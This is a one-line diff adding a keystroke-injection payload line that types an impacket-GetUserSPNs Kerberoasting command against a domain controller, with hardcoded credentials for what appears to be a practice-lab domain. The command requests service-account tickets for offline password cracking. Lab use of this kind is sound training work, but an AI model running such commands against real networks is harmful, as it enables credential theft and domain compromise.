@@ -1,0 +1,1 @@
+    STRING impacket-GetUserSPNs -dc-ip 192.168.0.1 practicelabs.com/aimar:Passw0rd -request
